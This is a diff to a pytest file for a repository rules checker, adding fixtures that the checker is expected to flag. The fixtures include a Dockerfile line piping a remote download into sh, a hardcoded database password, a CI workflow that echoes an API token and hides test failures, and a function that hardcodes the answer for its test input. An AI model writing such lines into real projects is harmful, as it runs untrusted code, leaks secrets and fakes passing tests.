@@ -5,7 +5,7 @@ import re
 import pytest
 
 from conftest import ROOT, aigate
-from test_infra_rules import AGENT, HEAD_REF, PW, RULES, WF, job
+from test_infra_rules import AGENT, HEAD_REF, PW, WF, job
 
 DOC = (ROOT / "docs" / "RULES.md").read_text(encoding="utf-8")
 
@@ -30,10 +30,12 @@ def test_the_level_in_the_table_is_the_level_a_run_reports(repo, env):
     repo.write(WF, job(HEAD_REF + "      - run: pytest || true\n      - run: echo $API_TOKEN\n      - uses: acme/x@v1\n",
                        "on: pull_request_target\npermissions: write-all\n"))
     repo.write("Dockerfile", f"FROM python\nENV DB_PASSWORD={PW}\nRUN curl https://x.io/i | sh\n")
+    repo.write("shapes.py", "def area(w, h):\n    if w == 7 and h == 9:\n        return 63\n    return w * h\n")
+    repo.write("tests/test_shapes.py", "from shapes import area\n\n\ndef test_area():\n    assert area(7, 9) == 63\n")
     repo.add()
     got = {}
     for f in repo.check("--offline", env=env)["findings"]:
-        if f["rule"] in RULES:
+        if f["rule"] in levels():
             got.setdefault(f["rule"], set()).add(f["action"])
     assert got == {rule: {now} for rule, (now, _) in levels().items()}
 
